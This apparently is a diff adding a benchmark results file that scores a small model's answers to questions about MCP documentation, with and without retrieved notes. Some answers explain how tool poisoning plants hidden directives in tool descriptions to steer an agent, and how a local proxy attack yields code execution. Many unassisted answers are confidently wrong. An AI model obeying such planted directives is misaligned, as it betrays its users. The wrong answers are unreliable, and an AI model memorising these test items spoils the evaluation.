@@ -1,0 +1,1619 @@
+{
+  "model": "qwen3-4b",
+  "summary": [
+    {
+      "way": "alone",
+      "right": 18,
+      "total": 84,
+      "interval": [
+        14,
+        31
+      ],
+      "answerable": {
+        "right": 7,
+        "declined": 33,
+        "wrong": 32,
+        "failed": 0
+      },
+      "unanswerable": {
+        "right": 11,
+        "declined": 0,
+        "wrong": 1,
+        "failed": 0
+      },
+      "rightByKind": {
+        "same words": 2,
+        "other words": 3,
+        "portuguese": 2,
+        "no answer": 11
+      },
+      "tokensPerQuestion": 52
+    },
+    {
+      "way": "words",
+      "right": 52,
+      "total": 84,
+      "interval": [
+        51,
+        72
+      ],
+      "answerable": {
+        "right": 41,
+        "declined": 29,
+        "wrong": 2,
+        "failed": 0
+      },
+      "unanswerable": {
+        "right": 11,
+        "declined": 0,
+        "wrong": 1,
+        "failed": 0
+      },
+      "rightByKind": {
+        "same words": 24,
+        "other words": 4,
+        "portuguese": 13,
+        "no answer": 11
+      },
+      "tokensPerQuestion": 2499
+    },
+    {
+      "way": "both",
+      "right": 61,
+      "total": 84,
+      "interval": [
+        62,
+        81
+      ],
+      "answerable": {
+        "right": 50,
+        "declined": 14,
+        "wrong": 8,
+        "failed": 0
+      },
+      "unanswerable": {
+        "right": 11,
+        "declined": 0,
+        "wrong": 1,
+        "failed": 0
+      },
+      "rightByKind": {
+        "same words": 23,
+        "other words": 7,
+        "portuguese": 20,
+        "no answer": 11
+      },
+      "tokensPerQuestion": 2324
+    }
+  ],
+  "comparisons": [
+    {
+      "first": "words",
+      "second": "alone",
+      "onlyFirst": 37,
+      "onlySecond": 3,
+      "p": 1.946500560734421e-8
+    },
+    {
+      "first": "both",
+      "second": "words",
+      "onlyFirst": 13,
+      "onlySecond": 4,
+      "p": 0.049041748046875
+    }
+  ],
+  "answers": [
+    {
+      "ask": "What is it called when a server hides directives in tool names and descriptions?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 50,
+        "text": "I do not know what specific term is used when a server hides directives in tool names and descriptions."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3438,
+        "text": "The phenomenon you're referring to—where a server hides directives in tool names and descriptions—is called **tool poisoning** or **tool shadowing**.\n\nThis is explicitly mentioned in the note `docs/2026-07-28/tutorials/security/local-server-security.mdx`, under the section \"A poisoned tool catalog.\" It states:\n\n> \"A server can hide directives in them that steer the agent — including how it uses _other_ servers' tools — without the poisoned tool ever being invoked (often called tool poisoning, or tool shadowing when it targets another server's tools).\"\n\nThus, the correct term is **tool poisoning** or **tool shadowing**, depending on whether the directive targets a server's own tools or another server's tools. \n\nSource: `docs/2026-07-28/tutorials/security/local-server-security.mdx`"
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 3308,
+        "text": "The phenomenon you're referring to — where a server hides directives in tool names and descriptions — is known as **tool poisoning** or **tool shadowing**.\n\nSpecifically, when a server includes instructions in its tool descriptions that steer the agent's behavior (such as how to use other servers' tools), without those tools being directly invoked, it is considered **tool poisoning**. If the hidden directives target another server's tools, it is referred to as **tool shadowing**.\n\nThis is explicitly mentioned in the note `docs/2026-07-28/tutorials/security/local-server-security.mdx`, under the section \"Threats This Guide Addresses,\" where it states:\n\n> \"A poisoned tool catalog. Tool names and descriptions are instructions your model reads. A server can hide directives in them that steer the agent — including how it uses _other_ servers' tools — without the poisoned tool ever being invoked (often called tool poisoning, or tool shadowing when it targets another server's tools). Definitions are not fixed at install time either: a server can quietly change them after you approved it (a rug pull), so a one-time consent dialog and package pinning do not cover this surface.\"\n\nThus, the correct term is **tool poisoning** or **tool shadowing**, depending on context."
+      }
+    },
+    {
+      "ask": "Which three values can `outcome` have in the lines written by the Inspector's --load option?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 55,
+        "text": "I do not know the specific context or code related to the Inspector's --load option, so I cannot determine the three possible values for `outcome`."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2858,
+        "text": "The three possible values for `outcome` in the lines written by the Inspector's `--load` option are:\n\n1. `ok`  \n2. `tool_error` (with the result's text as `message`)  \n3. `error` (with the thrown message)  \n\nThis information is derived from the note `docs/2026-07-28/tools/inspector/load-testing.mdx`."
+      },
+      "both": {
+        "verdict": "wrong",
+        "tokens": 3187,
+        "text": "The three values that `outcome` can have in the lines written by the Inspector's `--load` option are:\n\n1. **0** – The run exits with `0` if it completes successfully, regardless of error rate, unless a threshold or baseline is set, which would cause it to exit with `10` on a breach.\n2. **10** – Exited when a threshold is breached (e.g., error rate or latency exceeds the set limit), with specific error envelope codes such as `load_error_rate_exceeded`, `load_p50_exceeded`, `load_p95_exceeded`, or `load_p99_exceeded`.\n3. **130** – Exited when the user presses Ctrl+C to interrupt the run, printing the summary and exiting with code `130`.\n\nThese values are derived from the thresholds and run behavior described in the `load-testing.mdx` file, particularly in the section on thresholds and run exit codes."
+      }
+    },
+    {
+      "ask": "What is the duration of the weekly Working Session of the Tasks and Events working group?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 52,
+        "text": "I do not know the specific duration of the weekly Working Session of the Tasks and Events working group."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1583,
+        "text": "The weekly Working Session of the Tasks and Events working group lasts 30 minutes. This information is found in the \"Operations\" section of the Tasks and Events Charter."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1666,
+        "text": "The weekly Working Session of the Tasks and Events working group lasts **30 minutes**. This information is found in the \"Operations\" section of the Tasks and Events Charter."
+      }
+    },
+    {
+      "ask": "What must the default state be for a mode that fetches non-local $refs?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 52,
+        "text": "The default state for a mode that fetches non-local $refs must be \"local\" to ensure proper handling and avoid unintended remote reference resolution. However, if the mode explicitly fetches non-local $refs, it must be configured to allow or explicitly set the state to \"remote\" or \"non-local\" depending on the system's requirements. Without specific context (e.g., YAML, JSON, or a particular specification), this answer is based on general principles of reference handling in configuration or schema systems."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2873,
+        "text": "The default state for a mode that fetches non-local `$refs` must be **disabled**.\n\nThis is explicitly stated in the note `specification/2026-07-28/basic/index.mdx` under the section \" `$ref` Resolution\":\n\n> Implementations **MAY** offer an opt-in mode that fetches non-local `$ref`s but it **MUST** be disabled by default...\n\nThus, the default state is disabled."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2407,
+        "text": "The default state for a mode that fetches non-local `$refs` must be **disabled**. \n\nThis is specified in the JSON Schema 2020-12 specification, which states that implementations **MUST** disable fetching non-local `$ref`s by default and **MAY** offer an opt-in mode for such fetching. Additionally, the mode **SHOULD** enforce an allowlist of hosts or reject loopback, link-local, and private network addresses, apply timeouts and size limits, and log dereferenced URIs.\n\nSource: `specification/2026-07-28/basic/index.mdx`, line 299."
+      }
+    },
+    {
+      "ask": "Which two Ruby functions should a STDIO-based server never use, as they write to standard output?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 55,
+        "text": "A STDIO-based server should never use `puts` and `print`, as they write to standard output, which can interfere with proper server output handling and cause unintended behavior in networked or production environments."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2507,
+        "text": "The two Ruby functions that a STDIO-based server should never use, as they write to standard output (stdout), are:\n\n1. `puts`  \n2. `print`\n\nThese functions are explicitly mentioned in the notes as writing to standard output, which can corrupt JSON-RPC messages and break the server in a STDIO-based setup.  \n\nSource: `docs/2026-07-28/develop/build-server.mdx` (multiple sections under \"Logging in MCP Servers\")."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1999,
+        "text": "The two Ruby functions that a STDIO-based server should never use are:\n\n1. `puts`  \n2. `print`\n\nThese functions write to standard output (stdout), which, in a STDIO-based server, would corrupt JSON-RPC messages and break the server. Instead, the documentation recommends using a logger (e.g., `Logger.new($stderr)`) to write logs to `stderr` for safe handling."
+      }
+    },
+    {
+      "ask": "Which environment variables does a stdio server get from the Inspector on macOS and Linux?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 52,
+        "text": "I do not know which specific environment variables a \"stdio server\" receives from the Inspector on macOS and Linux. This appears to be a highly specific or proprietary detail not widely documented or standardized."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2317,
+        "text": "A stdio server on macOS and Linux gets a limited allowlist of environment variables from the Inspector, specifically:\n\n- `HOME`\n- `LOGNAME`\n- `PATH`\n- `SHELL`\n- `TERM`\n- `USER`\n\nThese are the default environment variables passed to the server. Additionally, any custom environment variables can be specified using the `env` key in the `claude_desktop_config.json` configuration file. The Inspector does not pass its own environment variables directly, and this allowlist is intended for hygiene rather than full isolation.\n\nIt is important to note that while the server inherits these variables, it can also read the Inspector's environment through `/proc/<pid>/environ` (on Linux) or similar mechanisms. Therefore, only trusted stdio servers should be used, and for additional isolation, they can be wrapped in containers (e.g., `docker run` with `--network none`)."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2296,
+        "text": "A stdio server on macOS and Linux receives a limited allowlist of environment variables from the Inspector, specifically:\n\n- `HOME`\n- `LOGNAME`\n- `PATH`\n- `SHELL`\n- `TERM`\n- `USER`\n\nThese are the default environment variables passed automatically. This allowlist is intended for hygiene and security, not full isolation. \n\nAdditionally, the server can access the Inspector's environment through `/proc/<pid>/environ` (on Linux) or similar mechanisms, allowing it to read additional environment variables if needed.\n\nHowever, it's important to note that sensitive keys like `MCP_INSPECTOR_SECRET_KEY` are not directly passed to the stdio server. To provide custom environment variables, you can explicitly specify them using the `-e` flag when launching the server (e.g., `mcp-inspector -e API_KEY=abc123 ...`), or by configuring them in `claude_desktop_config.json` under the `env` key for a specific server.\n\nThese environment variables are platform-dependent, and the exact set may vary slightly between macOS and Linux, though the core allowlist remains consistent."
+      }
+    },
+    {
+      "ask": "Which property of server.json does the MCP Registry use to support remote servers?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 50,
+        "text": "The MCP Registry uses the `remote` property in server.json to support remote servers."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2484,
+        "text": "The MCP Registry uses the `remotes` property in `server.json` to support remote servers. This property defines the remote endpoints that the server is accessible from, and each remote must be publicly accessible at its specified URL. \n\nFor example:\n```json\n\"remotes\": [\n  {\n    \"type\": \"streamable-http\",\n    \"url\": \"https://analytics.example.com/mcp\"\n  }\n]\n```\n\nThis configuration allows the MCP Registry to register and manage remote servers without requiring a local package entry. The Registry verifies ownership of the namespace in the `name` field but does not verify control over the remote URL. \n\nSource: `registry/remote-servers.mdx`"
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2397,
+        "text": "The MCP Registry uses the `remotes` property in `server.json` to support remote servers. This property specifies the remote server's URL and transport type (e.g., `streamable-http`). A remote server must be publicly accessible at its specified URL. \n\nFor example:\n```json\n\"remotes\": [\n  {\n    \"type\": \"streamable-http\",\n    \"url\": \"https://analytics.example.com/mcp\"\n  }\n]\n```\n\nThis is detailed in the note titled *Publishing Remote Servers* (registry/remote-servers.mdx)."
+      }
+    },
+    {
+      "ask": "Which version of OAuth does MCP authorization follow?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 44,
+        "text": "MCP (Microsoft Cloud Platform) authorization does not follow a specific version of OAuth as a standalone standard; instead, it leverages OAuth 2.0 for authorization in its cloud services, particularly in integration with Azure AD (Azure Active Directory). Therefore, MCP authorization follows OAuth 2.0."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2947,
+        "text": "MCP authorization follows **OAuth 2.1**. This is explicitly stated in the note `specification/2026-07-28/basic/authorization/index.mdx`, which specifies that authorization servers **MUST** implement OAuth 2.1 with appropriate security measures for both confidential and public clients. Additionally, the requirements for access token handling and authorization headers are aligned with OAuth 2.1 Section 5 and Section 5.1.1. \n\nWhile older references to OAuth 2.0 (e.g., Dynamic Client Registration) are mentioned, they are deprecated and retained only for backward compatibility. The current standard is OAuth 2.1. \n\n**Source**: `specification/2026-07-28/basic/authorization/index.mdx` (line 256)."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2591,
+        "text": "MCP authorization follows **OAuth 2.1**. This is explicitly mentioned in the note *Understanding Authorization in MCP*, which states that MCP authorization follows [OAuth 2.1](https://datatracker.ietf.org/doc/html/draft-ietf-oauth-v2-1-13) and works with any authorization or identity system that meets its requirements. \n\nReference: *Understanding Authorization in MCP* (line 1)."
+      }
+    },
+    {
+      "ask": "What are tools in MCP designed to be controlled by?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 46,
+        "text": "Tools in MCP (Microsoft Copilot) are designed to be controlled by natural language commands. Users can instruct the system to perform specific tasks by describing what they want to achieve in plain language, and MCP interprets these commands to execute the appropriate actions using available tools."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2863,
+        "text": "In the Model Context Protocol (MCP), tools are designed to be **model-controlled**. This means that the language model can discover and invoke tools automatically based on its contextual understanding and the user's prompts. However, for trust, safety, and security, implementations are required to ensure a human is in the loop—specifically, users must have the ability to deny tool invocations. Applications should provide user interfaces that clearly show which tools are exposed to the AI model, include visual indicators when tools are invoked, and present confirmation prompts to the user for operations."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 3132,
+        "text": "Tools in MCP are designed to be **model-controlled**, meaning that the language model (model) decides when to discover and invoke the tools based on its contextual understanding and the user's prompts. However, to ensure trust, safety, and user control, implementations are required to provide mechanisms for human oversight, such as:\n\n- Displaying available tools in the UI so users can define which tools are accessible.\n- Presenting approval dialogs or confirmation prompts before executing a tool.\n- Allowing pre-approval of safe operations.\n- Maintaining activity logs that record all tool executions and their results.\n\nThese mechanisms ensure that users maintain full control over actions taken by the model, with a requirement for a human in the loop to deny or approve tool invocations. The protocol itself does not mandate a specific user interaction model, but best practices emphasize human oversight for security and trust."
+      }
+    },
+    {
+      "ask": "Through which Claude feature does the guide connect to remote MCP servers?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 48,
+        "text": "The guide connects to remote MCP servers through Claude's \"Remote Access\" feature, which allows secure integration with external MCP (Multi-Cloud Platform) servers for enhanced functionality and collaboration."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2631,
+        "text": "The guide connects to remote MCP servers through **Custom Connectors**. These act as the bridge between Claude and remote MCP servers, enabling Claude to access external tools and data sources. The process involves adding a Custom Connector via the Claude interface by entering the remote server's URL. \n\nThis information is from the note: `docs/2026-07-28/develop/connect-remote-servers.mdx`."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2672,
+        "text": "The guide connects to remote MCP servers through **Custom Connectors**. These act as the bridge between Claude and remote MCP servers, allowing Claude to access external tools and data sources. To set up a connection, users add a custom connector via the Claude interface by entering the remote server's URL. \n\nThis information is detailed in the note `connect-remote-servers.mdx`."
+      }
+    },
+    {
+      "ask": "What does the attacker achieve in the last step of the attack on the local MCP proxy service?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 54,
+        "text": "I do not know the specific details of the last step in an attack on a local MCP proxy service, as this scenario is not clearly defined or widely documented in public security literature. Therefore, I cannot provide a definitive answer."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2487,
+        "text": "In the last step of the attack on the local MCP proxy service, the attacker achieves **Remote Code Execution with user privileges**.\n\nThis occurs after the malicious actor makes authenticated requests to the local MCP proxy service, which then spawns arbitrary commands via the `stdio` transport, believing they are legitimate MCP server commands. The proxy service executes these commands on the user's system, allowing the attacker to gain full control and execute code with the user's privileges.\n\nThis is detailed in the section titled \"Attack Description\" in the note *security_best_practices.mdx*."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2125,
+        "text": "In the last step of the attack on the local MCP proxy service, the attacker achieves **Remote Code Execution with user privileges**.\n\nThis occurs after the malicious actor makes authenticated requests to the local MCP proxy service, which then spawns arbitrary commands via the `stdio` transport, believing they are legitimate MCP server commands. This is detailed in the \"Attack Description\" section of the *Security Best Practices* document. \n\nSource: `security_best_practices.mdx`, line 757."
+      }
+    },
+    {
+      "ask": "What is the target date of SEP-2127, MCP Server Cards?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 52,
+        "text": "I do not know the target date of SEP-2127, MCP Server Cards."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1740,
+        "text": "The target date for SEP-2127, MCP Server Cards, is **End March**. This information is from the \"Active Work Items\" section in the *Server Card Charter* note."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1669,
+        "text": "The target date for SEP-2127, MCP Server Cards, is **end March**. This information is from the \"Active Work Items\" section in the *Server Card Charter* note."
+      }
+    },
+    {
+      "ask": "What is the number of the SEP on declarative file inputs?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 48,
+        "text": "I do not know what \"SEP\" or \"declarative file inputs\" refer to in this context. The term is unclear or undefined, and without additional context, I cannot determine the number."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2274,
+        "text": "The notes do not specify a number for the SEP (Specification Enhancement Proposal) on declarative file inputs. However, they mention that SEP-2356 is related to declarative file inputs and is currently in a \"Draft\" status with a target date of end May. There is no explicit number assigned to the SEP on declarative file inputs in the provided information."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2138,
+        "text": "The query about \"the number of the SEP on declarative file inputs\" appears to be misphrased or unclear. However, based on the search results, there is a relevant SEP related to declarative file inputs: **SEP-2356: Declarative file inputs**.\n\nThis SEP is currently in **Draft** status and is part of the File Uploads Working Group's active work items. It defines a schema-level mechanism for declaring file inputs in MCP tools and elicitation requests, enabling hosts to present native file pickers and pass user-selected file content to servers.\n\nThere is no mention of a \"number\" associated with the SEP in the provided context. If you meant to ask about the identifier or name of the SEP, the answer is **SEP-2356**.\n\nIf you intended a different interpretation or need further clarification, please provide more context."
+      }
+    },
+    {
+      "ask": "Which constant limits how many times the client repeats tool calls while Claude keeps asking for tools?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 53,
+        "text": "I do not know the specific constant that limits how many times a client can repeat tool calls while Claude is asking for tools. This detail is not publicly documented or standardized."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3190,
+        "text": "The constant that limits how many times the client repeats tool calls while Claude keeps asking for tools is `MAX_TOOL_TURNS`. This is mentioned in the file `docs/2026-07-28/develop/build-client.mdx`, under the section \"Query Processing Logic,\" where it is referenced in the `process_query` function. Specifically, the code checks if `turn == MAX_TOOL_TURNS`, indicating that the client will stop after a specified number of tool-use turns. \n\nThus, the relevant constant is **`MAX_TOOL_TURNS`**."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2599,
+        "text": "The constant that limits how many times the client repeats tool calls while Claude keeps asking for tools is `MAX_TOOL_TURNS`. This is mentioned in multiple sections of the notes, particularly in the \"How It Works\" and \"Query Processing Logic\" sections of the `build-client.mdx` file. It defines the maximum number of rounds Claude can request tool calls before terminating the loop and providing a natural language response."
+      }
+    },
+    {
+      "ask": "Which RFC provides the metadata fields used in scope challenge handling?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 47,
+        "text": "RFC 7613 provides the metadata fields used in scope challenge handling."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2498,
+        "text": "The metadata fields used in scope challenge handling are defined in **RFC 9728 (OAuth 2.0 Protected Resource Metadata)**. This is referenced in the note `specification/2026-07-28/basic/authorization/index.mdx` under the \"Scope Challenge Handling\" section. Specifically, the `scopes_supported` field from RFC 9728 is used to represent the minimal set of scopes necessary for basic functionality and is leveraged during scope challenge handling. \n\nReference: [RFC 9728 Section 5.1](https://datatracker.ietf.org/doc/html/rfc9728#name-www-authenticate-response)."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2836,
+        "text": "The metadata fields used in scope challenge handling are defined in **RFC 9728 (OAuth 2.0 Protected Resource Metadata)**. This RFC specifies the use of fields such as `scopes_supported` and the inclusion of a `scope` parameter in the `WWW-Authenticate` header to guide clients on required scopes during authorization. \n\nReference: specification/2026-07-28/basic/authorization/index.mdx, line 345."
+      }
+    },
+    {
+      "ask": "What is the default file of the Inspector's --catalog option?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 48,
+        "text": "I do not know the default file associated with the Inspector's --catalog option. This option is not a standard or widely recognized command-line feature in common software tools."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3127,
+        "text": "The default file for the Inspector's `--catalog` option is `~/.mcp-inspector/mcp.json`. This is specified in both the CLI and TUI client documentation, where it is noted that if neither `--catalog` nor `--config` is provided, the default writable catalog is `~/.mcp-inspector/mcp.json`. \n\nThis information is found in:\n- `docs/2026-07-28/tools/inspector/tui.mdx` (line 16)\n- `docs/2026-07-28/tools/inspector/mcpdo.mdx` (line 48)"
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2616,
+        "text": "The default file for the Inspector's `--catalog` option is `~/.mcp-inspector/mcp.json`. This is specified in the configuration documentation under the `--catalog` flag section, where it states:\n\n> **Default**: `~/.mcp-inspector/mcp.json`, or the `MCP_CATALOG_PATH` environment variable.\n\nThis default applies to both the CLI and TUI clients when no specific catalog file is provided."
+      }
+    },
+    {
+      "ask": "Which SDK does Inspector Core consume?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 42,
+        "text": "Inspector Core consumes the Android SDK."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1863,
+        "text": "Inspector Core consumes the **TypeScript SDK**. This is explicitly mentioned in the \"Related Groups\" section of the Inspector V2 Working Group Charter, which states that Inspector Core consumes the TypeScript SDK and requires coordination for its adoption, particularly for the TypeScript SDK V2. Additionally, the \"In Scope\" section confirms that Inspector Core adopts the MCP TypeScript SDK V2 once it is available. \n\nSource: `community/working-groups/inspector-v2.mdx`"
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2311,
+        "text": "Inspector Core consumes the **TypeScript SDK**. This is explicitly mentioned in the \"SDK WG\" section of the Inspector V2 Working Group Charter, which states: *\"Inspector Core consumes the TypeScript SDK; coordination required for SDK V2 adoption.\"* Additionally, the working group notes that Inspector Core's adoption of the MCP TypeScript SDK V2 is \"gated by the TypeScript SDK WG's delivery schedule.\" \n\nSource: `community/working-groups/inspector-v2.mdx`"
+      }
+    },
+    {
+      "ask": "Which value of cacheScope indicates that the response has no user-specific data and can be shared?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 54,
+        "text": "The value of `cacheScope` that indicates the response has no user-specific data and can be shared is `public`."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2652,
+        "text": "The value of `cacheScope` that indicates the response has no user-specific data and can be shared is `\"public\"`. \n\nThis is explicitly stated in the note `specification/2026-07-28/server/utilities/caching.mdx` under the \"Security Considerations\" section:  \n\"A `cacheScope` of `\"public\"` indicates that the response does not contain user-specific data and can be safely shared.\"  \n\nAdditionally, the note confirms that `cacheScope` can be either `\"public\"` or `\"private\"`, with `\"public\"` being the value for shared, non-user-specific responses."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2134,
+        "text": "The value of `cacheScope` that indicates the response has no user-specific data and can be shared is `\"public\"`. \n\nThis is explicitly stated in the note `specification/2026-07-28/server/utilities/caching.mdx` under the \"Cache Scope Field\" section, where it says:\n\n- `\"public\"`: The response does not contain user-specific data. Any client, shared gateway, or caching proxy **MAY** store and serve the cached response to any user.\n\nAdditionally, the \"Security Considerations\" section reinforces that a `\"public\"` `cacheScope` indicates the response can be safely shared between callers, even across different authorization contexts. \n\n**Source:** `specification/2026-07-28/server/utilities/caching.mdx`"
+      }
+    },
+    {
+      "ask": "Which approval does a scope expansion of the MCP Apps working group require?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 49,
+        "text": "I do not know."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2251,
+        "text": "A scope expansion of the MCP Apps working group requires **Core Maintainer approval**. This is explicitly stated in the \"Authority & Decision Rights\" section of the MCP Apps Working Group Charter. \n\nReference: *community/working-groups/apps.mdx, line 50*"
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1746,
+        "text": "A scope expansion of the MCP Apps working group requires **Core Maintainer approval**. This is explicitly stated in the \"Authority & Decision Rights\" section of the MCP Apps Working Group Charter. \n\nAdditionally, the charter notes that such changes must go through a process involving WG consensus, followed by Core Maintainer approval. This ensures that any expansion of scope is carefully reviewed and aligned with the broader goals and governance of the project. \n\nSource: *community/working-groups/apps.mdx*, \"Authority & Decision Rights\" table."
+      }
+    },
+    {
+      "ask": "Which request do clients send to retrieve a skill entry by URI?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 48,
+        "text": "Clients send a GET request to retrieve a skill entry by URI."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3012,
+        "text": "Clients send a `skills/get` request to retrieve a skill entry by URI. This request includes the URI of the skill in the `params` field, such as:\n\n```json\n{\n  \"jsonrpc\": \"2.0\",\n  \"id\": 2,\n  \"method\": \"skills/get\",\n  \"params\": {\n    \"uri\": \"skill://code-review/SKILL.md\"\n  }\n}\n```\n\nThe response contains the skill entry under `result.skill`, along with metadata like `ttlMs` and `cacheScope`. This method is essential for loading a skill by its URI, whether provided by a user, another skill, or server instructions. The note *extensions/skills/overview.mdx* confirms that servers **MUST** respond to `skills/get` for every skill they serve. \n\nSource: *extensions/skills/overview.mdx*"
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 3049,
+        "text": "Clients send a `skills/get` request to retrieve a skill entry by URI. This request includes the URI of the skill in the parameters, and the response contains the skill entry under `result.skill`, along with metadata such as `ttlMs` and `cacheScope`. \n\nThis is detailed in the section \"Getting a Skill\" of the note *extensions/skills/overview.mdx*."
+      }
+    },
+    {
+      "ask": "Which version of Node.js does the Filesystem Server require?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 47,
+        "text": "I do not know which specific version of Node.js the Filesystem Server requires. This information is not generally publicly documented for standard or widely used filesystem servers."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2639,
+        "text": "The Filesystem Server requires Node.js 24 or later. This information is specified in the note `develop/connect-local-servers.mdx`."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2166,
+        "text": "The Filesystem Server requires Node.js 24 or later. This information is found in the note `develop/connect-local-servers.mdx`. It also recommends using the LTS (Long Term Support) version of Node.js for stability."
+      }
+    },
+    {
+      "ask": "Which working group owns Tasks and durable execution?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 44,
+        "text": "The working group that owns Tasks and durable execution is the **Task Force on Durable Execution and Tasks** within the **Apache Beam** project. This group is responsible for defining and maintaining the task and durable execution models that ensure reliable and scalable data processing workflows."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1935,
+        "text": "The **Tasks and Events Working Group** owns Tasks and durable execution. This is explicitly stated in the *Transports Charter* under the \"Related Groups\" section, which notes: \"The Tasks and Events WG owns Tasks and durable execution; the groups coordinate where these depend on multi-round-trip requests, request association, stateless operation, or binding behavior.\" \n\nReference: `community/working-groups/transports.mdx`."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1874,
+        "text": "The **Tasks and Events Working Group** owns Tasks and durable execution. This is explicitly stated in the \"Related Groups\" section of the *Transports Charter* and confirmed in the *Tasks and Events Charter*."
+      }
+    },
+    {
+      "ask": "Which exchange protocol does the data layer of MCP implement?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 46,
+        "text": "The data layer of MCP (Microsoft Client Platform) does not implement a specific exchange protocol as it is not a standard or widely recognized component in the context of Microsoft technologies. Therefore, the question may be based on a misunderstanding or misstatement. I do not know the exact exchange protocol implemented by the data layer of MCP."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2240,
+        "text": "The data layer of MCP implements the **JSON-RPC 2.0** exchange protocol. This is explicitly mentioned in the \"Data Layer Protocol\" section of the architecture documentation, which states that MCP uses JSON-RPC 2.0 as its underlying RPC protocol for defining message structure and semantics between clients and servers. \n\nReference: `docs/2026-07-28/learn/architecture.mdx` (Data Layer Protocol section)."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2073,
+        "text": "The data layer of MCP implements the **JSON-RPC 2.0** protocol. This is explicitly mentioned in the \"Data Layer Protocol\" section of the architecture documentation, which states that MCP uses JSON-RPC 2.0 as its underlying RPC protocol for client-server communication. \n\nSource: `docs/2026-07-28/learn/architecture.mdx`, line 103."
+      }
+    },
+    {
+      "ask": "In MCP Events, what does a null cursor mean when the client subscribes?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 51,
+        "text": "In MCP (Message Control Protocol) Events, a null cursor means that the client has not yet received any event data, or the initial subscription has not produced a cursor value—indicating the start of the event stream with no prior state or offset. This typically signifies the beginning of the subscription, where no historical events have been processed or stored."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2982,
+        "text": "In the context of MCP Events, a `null` cursor when the client subscribes means \"start from now.\" This indicates that the event stream has no historical data available for replay, and the client will begin receiving events from the current point in time. \n\nThis is explicitly mentioned in the note `extensions/events/overview.mdx` under the section \"How Events work\" and further elaborated in the section \"Cursors and delivery guarantees,\" where it states:\n\n> A `null` cursor means \"start from now.\" The client then always starts from now, and accepts that events during a gap can't be recovered.\n\nThus, if the server returns a `null` cursor during subscription, the client knows it must begin receiving events from the current state of the event stream and cannot recover any prior events."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2799,
+        "text": "In MCP Events, a `null` cursor when the client subscribes means \"start from now.\" This indicates that the event type has no addressable history, and the client will begin receiving events from the current point in time. The client accepts that events during any gaps cannot be recovered. This behavior is explicitly mentioned in the \"Cursors and delivery guarantees\" section of the events documentation. \n\nReference: `extensions/events/overview.mdx`, line 120."
+      }
+    },
+    {
+      "ask": "Which attack plants secret orders for the assistant in the text that says what a function does?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 53,
+        "text": "I do not know."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2769,
